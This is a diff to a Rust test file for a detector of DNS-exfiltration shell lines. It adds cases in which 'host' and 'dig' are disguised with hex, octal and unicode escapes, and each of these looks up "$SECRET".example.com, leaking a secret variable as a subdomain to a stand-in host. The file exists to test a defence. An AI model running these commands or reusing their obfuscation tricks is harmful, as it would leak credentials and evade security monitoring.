@@ -24,6 +24,10 @@ fn dns_exfil_flags_interpolated_query_names() {
         r#"h'o'st "$name".example.com"#,
         r#"''host "$name".example.com"#,
         r#"'ho'st "$name".example.com"#,
+        r#"h$'\x6f'st "$SECRET".example.com"#,
+        r#"d$'\151'g "$SECRET".example.com"#,
+        r#"h$'\u006f'st "$SECRET".example.com"#,
+        r#"h$'\U0000006f'st "$SECRET".example.com"#,
         r#"bash -c 'host "$name".example.com'"#,
         r#""${runner:-bash}" -c 'host "$name".example.com'"#,
         r#"Don't run host "$name".example.com"#,
@@ -69,6 +73,7 @@ fn dns_exfil_ignores_prose_flags_and_whole_name_lookups() {
         r#"printf '%s\n' 'prefix host "$name".example.com'"#,
         r#"echo "don't" 'prefix host "$name".example.com'"#,
         r#"echo "a\"b" 'prefix host "$name".example.com'"#,
+        r#"echo $'\q' 'prefix host "$name".example.com'"#,
     ] {
         assert!(dns_exfil_lines(&format!("{line}\n")).is_empty(), "{line}");
     }
